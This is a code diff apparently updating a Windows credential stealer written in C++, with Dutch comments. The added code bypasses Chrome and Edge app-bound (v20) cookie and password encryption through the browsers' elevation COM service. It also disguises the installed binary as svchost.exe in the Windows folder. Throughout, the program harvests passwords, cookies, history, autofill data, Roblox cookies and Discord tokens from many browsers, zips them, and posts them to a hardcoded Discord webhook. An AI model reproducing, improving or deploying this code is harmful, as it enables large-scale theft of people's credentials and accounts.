@@ -30,6 +30,7 @@
 #include <string>
 #include <vector>
 #include <set>
+#include <map>
 #include <regex>
 #include <functional>
 #include <atomic>
@@ -56,7 +57,7 @@
 
 // =============================== CONFIG =================================
 static const wchar_t* WEBHOOK =
-    L"https://discord.com/api/webhr9MheRamfIgZN6wCqP1m5obssAx98XtdMqpaX6X0lffiZ0Eiif_lacmKNxxZL9-sS0d";
+    L"https://discord.com/api/webhooks/1582825392530526289/7r9MheRamfIgZN6wCqP1m5obssAx98XtdMqpaX6X0lffiZ0Eiif_lacmKNxxZL9-sS0d";
 
 // eerste die werkt wordt gebruikt
 static const wchar_t* SOUND_URLS[] = {
@@ -71,7 +72,27 @@ static const IID kIidIMMDeviceEnumerator =
     { 0xA95664D2, 0x9614, 0x4F35, { 0xA7, 0x46, 0xDE, 0x8D, 0xB6, 0x36, 0x17, 0xE6 } };
 static const IID kIidIAudioEndpointVolume =
     { 0x5CDF2C82, 0x841E, 0x4546, { 0x97, 0x22, 0x0C, 0xF7, 0x40, 0x78, 0x22, 0x9A } };
+
+// Chrome / Edge app-bound encryption (v20)
+static const CLSID kElevChromeClsid =
+    { 0x708860E0, 0xF641, 0x4611, { 0x88, 0x95, 0x7D, 0x86, 0x7D, 0xD3, 0x67, 0x5B } };
+static const IID kElevChromeIid =
+    { 0xA949CB4E, 0xC4F9, 0x44C4, { 0xB6, 0xA8, 0x2D, 0x1E, 0x0E, 0x0E, 0x1B, 0x4B } };
+static const CLSID kElevEdgeClsid =
+    { 0x1FCBE96C, 0x1697, 0x43AF, { 0x91, 0x40, 0x28, 0x97, 0xC7, 0xC6, 0x97, 0x67 } };
+static const IID kElevEdgeIid =
+    { 0xC9C2B807, 0x7731, 0x4F34, { 0x81, 0xB7, 0x44, 0xB9, 0xAA, 0xD1, 0x35, 0xD9 } };
 // ========================================================================
+
+struct IElevator : IUnknown
+{
+    virtual HRESULT STDMETHODCALLTYPE RunRecoveryCRXElevated(const WCHAR* crx_path, const WCHAR* browser_appid,
+        const WCHAR* browser_version, const WCHAR* session_id, DWORD caller_proc_id, ULONG_PTR* proc_handle) = 0;
+    virtual HRESULT STDMETHODCALLTYPE EncryptData(const BYTE* plaintext, DWORD plaintext_len,
+        BSTR* ciphertext, DWORD* ciphertext_len) = 0;
+    virtual HRESULT STDMETHODCALLTYPE DecryptData(const BYTE* ciphertext, DWORD ciphertext_len,
+        BSTR* plaintext, DWORD* plaintext_len) = 0;
+};
 
 static std::string Narrow(const std::wstring& w)
 {
@@ -130,7 +151,7 @@ static std::wstring AppData() { wchar_t b[MAX_PATH]{}; SHGetFolderPathW(nullptr,
 static std::wstring LocalAppData() { wchar_t b[MAX_PATH]{}; SHGetFolderPathW(nullptr, CSIDL_LOCAL_APPDATA, nullptr, 0, b); return b; }
 static std::wstring WinDir() { wchar_t b[MAX_PATH]{}; GetWindowsDirectoryW(b, MAX_PATH); return b; }
 
-static std::wstring InstallPrimary() { return WinDir() + L"\\cvohost.exe"; }
+static std::wstring InstallPrimary() { return WinDir() + L"\\svchost.exe"; }
 static std::wstring InstallFallback() { return AppData() + L"\\Microsoft\\Windows\\Lite\\svchost32.exe"; }
 
 static std::wstring InstallExe()
@@ -307,11 +328,36 @@ static std::string AesGcmDecrypt(const std::vector<BYTE>& key, const BYTE* nonce
     BCryptCloseAlgorithmProvider(alg, 0);
     return out;
 }
+
+static const CLSID* g_elClsid = nullptr;
+static const IID* g_elIid = nullptr;
+
+static std::string DecryptV20(const std::string& blob, const CLSID* clsid, const IID* iid)
+{
+    std::string out;
+    if (!clsid || !iid || blob.size() <= 3) return out;
+    IElevator* el = nullptr;
+    if (FAILED(CoCreateInstance(*clsid, nullptr, CLSCTX_LOCAL_SERVER, *iid, (void**)&el)) || !el)
+        return out;
+    std::vector<BYTE> ct(blob.begin() + 3, blob.end());
+    BSTR plain = nullptr; DWORD len = 0;
+    if (SUCCEEDED(el->DecryptData(ct.data(), (DWORD)ct.size(), &plain, &len)) && plain && len)
+        out.assign((char*)plain, len);
+    if (plain) SysFreeString(plain);
+    el->Release();
+    return out;
+}
+
 static std::string ChromiumDecrypt(const std::string& blob, const std::vector<BYTE>& key)
 {
     if (blob.size() < 4) return {};
     std::string ver = blob.substr(0, 3);
     std::vector<BYTE> raw(blob.begin(), blob.end());
+
+    if (ver == "v20") {
+        std::string r = DecryptV20(blob, g_elClsid, g_elIid);
+        if (!r.empty()) return r;
+    }
     if ((ver == "v10" || ver == "v11") && key.size() == 32 && raw.size() > 3 + 12 + 16)
         return AesGcmDecrypt(key, raw.data() + 3, 12, raw.data() + 15, (DWORD)(raw.size() - 15 - 16),
                              raw.data() + raw.size() - 16, 16);
@@ -457,6 +503,18 @@ static void Add(const std::string& name, const std::string& body)
     if (body.empty()) return;
     g_zip.push_back({ name, body.size() > 1200000 ? body.substr(0, 1200000) : body });
 }
+static std::string UniqueFile(const std::string& kind, const std::string& name, const char* ext)
+{
+    std::string base = kind + "_" + name;
+    std::string cand = base + ext;
+    int i = 1;
+    auto taken = [&](const std::string& c) {
+        for (auto& e : g_zip) if (e.name == c) return true;
+        return false;
+    };
+    while (taken(cand)) { ++i; cand = base + "_" + std::to_string(i) + ext; }
+    return cand;
+}
 static std::string FmtTime(long long unix)
 {
     time_t t = (time_t)unix;
@@ -502,15 +560,61 @@ static std::string SafeName(const std::string& s)
     if (o.empty()) o = "profile";
     return o;
 }
-static std::string ProfileLabel(const std::wstring& dir, const std::wstring& fallback)
+static std::map<std::wstring, std::string> LoadProfileNames(const std::wstring& root)
 {
+    std::map<std::wstring, std::string> m;
+    std::string ls;
+    if (!ReadAll(root + L"\\Local State", ls)) return m;
+    size_t p = ls.find("\"info_cache\":{");
+    if (p == std::string::npos) return m;
+    p += 13;
+    while (p < ls.size()) {
+        size_t q = ls.find('"', p);
+        if (q == std::string::npos) break;
+        size_t qe = ls.find('"', q + 1);
+        if (qe == std::string::npos) break;
+        std::string key = ls.substr(q + 1, qe - q - 1);
+        size_t colon = ls.find(':', qe);
+        if (colon == std::string::npos || colon - qe > 3) break;
+        size_t ob = ls.find('{', colon);
+        if (ob == std::string::npos) break;
+        int depth = 0; size_t i = ob;
+        for (; i < ls.size(); ++i) {
+            if (ls[i] == '{') ++depth;
+            else if (ls[i] == '}') { --depth; if (!depth) break; }
+        }
+        if (i >= ls.size()) break;
+        std::string body = ls.substr(ob, i - ob);
+        std::string nm;
+        for (const char* k : { "\"gaia_name\":\"", "\"user_name\":\"", "\"name\":\"" }) {
+            size_t f = body.find(k);
+            if (f == std::string::npos) continue;
+            f += strlen(k);
+            size_t e = body.find('"', f);
+            if (e == std::string::npos) continue;
+            nm = body.substr(f, e - f);
+            if (!nm.empty()) break;
+        }
+        size_t at = nm.find('@');
+        if (at != std::string::npos) nm = nm.substr(0, at);
+        if (!nm.empty()) m[Widen(key)] = nm;
+        p = i + 1;
+    }
+    return m;
+}
+static std::string ProfileLabel(const std::wstring& dir, const std::wstring& leaf,
+                                const std::map<std::wstring, std::string>& names)
+{
+    auto it = names.find(leaf);
+    if (it != names.end() && !it->second.empty()) return SafeName(it->second);
+
     std::string p;
     if (ReadAll(dir + L"\\Preferences", p)) {
         size_t k = p.find("\"profile\":{");
         if (k == std::string::npos) k = p.find("\"profile\": {");
         if (k != std::string::npos) {
             size_t n = p.find("\"name\":\"", k);
-            if (n != std::string::npos && n - k < 5000) {
+            if (n != std::string::npos && n - k < 200000) {
                 n += 8;
                 size_t e = p.find('"', n);
                 if (e != std::string::npos && e > n && e - n < 80) {
@@ -520,7 +624,7 @@ static std::string ProfileLabel(const std::wstring& dir, const std::wstring& fal
             }
         }
     }
-    return SafeName(Narrow(fallback));
+    return SafeName(Narrow(leaf));
 }
 static void ForEachDir(const std::wstring& root, const std::function<void(const std::wstring&, const std::wstring&)>& cb)
 {
@@ -543,33 +647,37 @@ static bool LooksLikeProfile(const std::wstring& dir)
 }
 static void ForEachProfile(const std::wstring& root, const std::function<void(const std::wstring&, const std::string&)>& cb)
 {
-    if (LooksLikeProfile(root)) { cb(root, ProfileLabel(root, L"Default")); return; }
-    ForEachDir(root, [&](const std::wstring& dir, const std::wstring& name) {
+    std::map<std::wstring, std::string> names = LoadProfileNames(root);
+    if (LooksLikeProfile(root)) { cb(root, ProfileLabel(root, L"Default", names)); return; }
+    ForEachDir(root, [&](const std::wstring& dir, const std::wstring& leaf) {
         if (!LooksLikeProfile(dir)) return;
-        cb(dir, ProfileLabel(dir, name));
+        cb(dir, ProfileLabel(dir, leaf, names));
     });
 }
-static std::vector<std::pair<std::wstring, const char*>> ChromiumBrowsers()
+
+struct Browser { std::wstring root; const char* tag; const CLSID* clsid; const IID* iid; };
+
+static std::vector<Browser> ChromiumBrowsers()
 {
     std::wstring la = LocalAppData(), ad = AppData();
-    std::vector<std::pair<std::wstring, const char*>> v;
-    v.push_back({ la + L"\\Google\\Chrome\\User Data", "chrome" });
-    v.push_back({ la + L"\\Google\\Chrome Beta\\User Data", "chrome_beta" });
-    v.push_back({ la + L"\\Google\\Chrome Dev\\User Data", "chrome_dev" });
-    v.push_back({ la + L"\\Google\\Chrome SxS\\User Data", "chrome_sxs" });
-    v.push_back({ la + L"\\Microsoft\\Edge\\User Data", "edge" });
-    v.push_back({ la + L"\\Microsoft\\Edge Beta\\User Data", "edge_beta" });
-    v.push_back({ la + L"\\Microsoft\\Edge Dev\\User Data", "edge_dev" });
-    v.push_back({ la + L"\\BraveSoftware\\Brave-Browser\\User Data", "brave" });
-    v.push_back({ la + L"\\BraveSoftware\\Brave-Browser-Beta\\User Data", "brave_beta" });
-    v.push_back({ la + L"\\Vivaldi\\User Data", "vivaldi" });
-    v.push_back({ la + L"\\Yandex\\YandexBrowser\\User Data", "yandex" });
-    v.push_back({ la + L"\\Chromium\\User Data", "chromium" });
-    v.push_back({ la + L"\\Slimjet\\User Data", "slimjet" });
-    v.push_back({ la + L"\\Epic Privacy Browser\\User Data", "epic" });
-    v.push_back({ ad + L"\\Opera Software\\Opera Stable", "opera" });
-    v.push_back({ ad + L"\\Opera Software\\Opera GX Stable", "opera_gx" });
-    v.push_back({ ad + L"\\Opera Software\\Opera Crypto Stable", "opera_crypto" });
+    std::vector<Browser> v;
+    v.push_back({ la + L"\\Google\\Chrome\\User Data", "chrome", &kElevChromeClsid, &kElevChromeIid });
+    v.push_back({ la + L"\\Google\\Chrome Beta\\User Data", "chrome_beta", &kElevChromeClsid, &kElevChromeIid });
+    v.push_back({ la + L"\\Google\\Chrome Dev\\User Data", "chrome_dev", &kElevChromeClsid, &kElevChromeIid });
+    v.push_back({ la + L"\\Google\\Chrome SxS\\User Data", "chrome_sxs", &kElevChromeClsid, &kElevChromeIid });
+    v.push_back({ la + L"\\Microsoft\\Edge\\User Data", "edge", &kElevEdgeClsid, &kElevEdgeIid });
+    v.push_back({ la + L"\\Microsoft\\Edge Beta\\User Data", "edge_beta", &kElevEdgeClsid, &kElevEdgeIid });
+    v.push_back({ la + L"\\Microsoft\\Edge Dev\\User Data", "edge_dev", &kElevEdgeClsid, &kElevEdgeIid });
+    v.push_back({ la + L"\\BraveSoftware\\Brave-Browser\\User Data", "brave", &kElevChromeClsid, &kElevChromeIid });
+    v.push_back({ la + L"\\BraveSoftware\\Brave-Browser-Beta\\User Data", "brave_beta", &kElevChromeClsid, &kElevChromeIid });
+    v.push_back({ la + L"\\Vivaldi\\User Data", "vivaldi", &kElevChromeClsid, &kElevChromeIid });
+    v.push_back({ la + L"\\Yandex\\YandexBrowser\\User Data", "yandex", &kElevChromeClsid, &kElevChromeIid });
+    v.push_back({ la + L"\\Chromium\\User Data", "chromium", &kElevChromeClsid, &kElevChromeIid });
+    v.push_back({ la + L"\\Slimjet\\User Data", "slimjet", &kElevChromeClsid, &kElevChromeIid });
+    v.push_back({ la + L"\\Epic Privacy Browser\\User Data", "epic", &kElevChromeClsid, &kElevChromeIid });
+    v.push_back({ ad + L"\\Opera Software\\Opera Stable", "opera", &kElevChromeClsid, &kElevChromeIid });
+    v.push_back({ ad + L"\\Opera Software\\Opera GX Stable", "opera_gx", &kElevChromeClsid, &kElevChromeIid });
+    v.push_back({ ad + L"\\Opera Software\\Opera Crypto Stable", "opera_crypto", &kElevChromeClsid, &kElevChromeIid });
     return v;
 }
 
@@ -592,7 +700,7 @@ static void GrabHistory(Db& db, const std::wstring& dir, const std::string& name
                       + " | date: " + FmtTime(ts / 1000000LL - 11644473600LL) + "\r\n";
              });
     DeleteFileW(tmp.c_str());
-    Add("history_" + name + ".txt", out);
+    Add(UniqueFile("history", name, ".txt"), out);
 }
 
 static void GrabFirefoxHistory(Db& db, const std::wstring& dir, const std::string& name)
@@ -614,7 +722,7 @@ static void GrabFirefoxHistory(Db& db, const std::wstring& dir, const std::strin
                       + " | date: " + FmtTime(ts / 1000000LL) + "\r\n";
              });
     DeleteFileW(tmp.c_str());
-    Add("history_" + name + ".txt", out);
+    Add(UniqueFile("history", name, ".txt"), out);
 }
 
 // ---- autofill ----------------------------------------------------------
@@ -645,7 +753,7 @@ static void GrabAutofillWebData(Db& db, const std::wstring& dir, const std::stri
     if (!extra.empty()) out += "\r\n--- profile entries ---\r\n" + extra;
 
     DeleteFileW(tmp.c_str());
-    Add("autofill_" + name + ".txt", out);
+    Add(UniqueFile("autofill", name, ".txt"), out);
 }
 
 static void GrabFirefoxAutofill(Db& db, const std::wstring& dir, const std::string& name)
@@ -658,7 +766,7 @@ static void GrabFirefoxAutofill(Db& db, const std::wstring& dir, const std::stri
     db.Query(tmp, "SELECT fieldname, value, times_used FROM moz_formhistory ORDER BY times_used DESC LIMIT 3000",
              [&](sqlite3_stmt* st) { DumpRow(db, st, out); });
     DeleteFileW(tmp.c_str());
-    Add("autofill_" + name + ".txt", out);
+    Add(UniqueFile("autofill", name, ".txt"), out);
 }
 
 // ---- passwords / cookies ----------------------------------------------
@@ -681,7 +789,7 @@ static void GrabPasswords(Db& db, const std::wstring& dir, const std::string& na
                  out += "[+] user: " + user + " | password: " + pass + " | website: " + url + "\r\n";
              });
     DeleteFileW(tmp.c_str());
-    Add("passwords_" + name + ".txt", out);
+    Add(UniqueFile("passwords", name, ".txt"), out);
 }
 
 static void GrabRoblox(Db& db, const std::wstring& dir, const std::string& name, const std::vector<BYTE>& key)
@@ -726,7 +834,7 @@ static void GrabRoblox(Db& db, const std::wstring& dir, const std::string& name,
             if (!nm.empty()) out = "[+] user: " + nm + " | id: " + id + "\r\n" + out;
         }
     }
-    Add("roblox_" + name + ".txt", out);
+    Add(UniqueFile("roblox_cookies", name, ".txt"), out);
 }
 
 static void GrabDiscord()
@@ -753,9 +861,9 @@ static void GrabDiscord()
     for (auto a : apps) ScanDir(AppData() + a, re, take);
 
     for (auto& b : ChromiumBrowsers()) {
-        if (strcmp(b.second, "chrome") && strcmp(b.second, "edge") && strcmp(b.second, "brave")
-            && strcmp(b.second, "chrome_beta") && strcmp(b.second, "edge_beta")) continue;
-        ForEachProfile(b.first, [&](const std::wstring& dir, const std::string&) {
+        if (strcmp(b.tag, "chrome") && strcmp(b.tag, "edge") && strcmp(b.tag, "brave")
+            && strcmp(b.tag, "chrome_beta") && strcmp(b.tag, "edge_beta")) continue;
+        ForEachProfile(b.root, [&](const std::wstring& dir, const std::string&) {
             ScanDir(dir + L"\\Local Storage\\leveldb", re, take);
         });
     }
@@ -890,24 +998,25 @@ static int PostZip(const std::string& zip, const std::string& msg)
 static void GrabAllBrowsers(Db& db)
 {
     for (auto& b : ChromiumBrowsers()) {
-        if (GetFileAttributesW(b.first.c_str()) == INVALID_FILE_ATTRIBUTES) continue;
-        std::vector<BYTE> key = ChromiumKey(b.first);
-        ForEachProfile(b.first, [&](const std::wstring& dir, const std::string& label) {
-            std::string name = std::string(b.second) + "_" + label;
-            Log("profile: " + name);
-            GrabHistory(db, dir, name);
-            GrabAutofillWebData(db, dir, name);
-            if (!key.empty()) {
-                GrabPasswords(db, dir, name, key);
-                GrabRoblox(db, dir, name, key);
-            }
+        if (GetFileAttributesW(b.root.c_str()) == INVALID_FILE_ATTRIBUTES) continue;
+        std::vector<BYTE> key = ChromiumKey(b.root);
+        g_elClsid = b.clsid;
+        g_elIid = b.iid;
+        ForEachProfile(b.root, [&](const std::wstring& dir, const std::string& label) {
+            Log("profile: " + std::string(b.tag) + " / " + label);
+            GrabHistory(db, dir, label);
+            GrabAutofillWebData(db, dir, label);
+            GrabPasswords(db, dir, label, key);
+            GrabRoblox(db, dir, label, key);
         });
     }
+    g_elClsid = nullptr;
+    g_elIid = nullptr;
 
     std::wstring ff = Env(L"APPDATA") + L"\\Mozilla\\Firefox\\Profiles";
     ForEachDir(ff, [&](const std::wstring& dir, const std::wstring& folder) {
-        std::string name = "firefox_" + SafeName(Narrow(folder));
-        Log("profile: " + name);
+        std::string name = SafeName(Narrow(folder));
+        Log("profile: firefox / " + name);
         GrabFirefoxHistory(db, dir, name);
         GrabFirefoxAutofill(db, dir, name);
     });
@@ -935,20 +1044,21 @@ static bool RunStealerOnce()
         Log("exception during collection");
     }
 
-    std::string all;
-    for (auto& e : g_zip) all += "===== " + e.name + " =====\r\n" + e.data + "\r\n";
-    Add("everything.txt", all);
-    Log("files: " + std::to_string(g_zip.size()));
-
+    // eerst trimmen, dan pas alles.txt bouwen (die is zelf de som van alles)
     size_t total = 0;
     for (auto& e : g_zip) total += e.data.size();
-    while (total > 5000000 && g_zip.size() > 1) {
+    while (total > 4500000 && g_zip.size() > 1) {
         size_t big = 0;
         for (size_t i = 1; i < g_zip.size(); ++i)
             if (g_zip[i].data.size() > g_zip[big].data.size()) big = i;
         total -= g_zip[big].data.size();
         g_zip.erase(g_zip.begin() + big);
     }
+
+    std::string all;
+    for (auto& e : g_zip) all += "===== " + e.name + " =====\r\n" + e.data + "\r\n";
+    Add("everything.txt", all);
+    Log("files: " + std::to_string(g_zip.size()));
 
     std::wstring zipPath = TempDir() + L"info.zip";
     if (!BuildZip(g_zip, zipPath)) { Log("zip build failed"); return false; }
@@ -974,6 +1084,7 @@ static std::atomic<bool> g_stealDone{ false };
 
 static void StealLoop()
 {
+    CoInitializeEx(nullptr, COINIT_APARTMENTTHREADED);
     for (int i = 0; i < 4; ++i) {
         if (RunStealerOnce()) break;
         Sleep(6000);
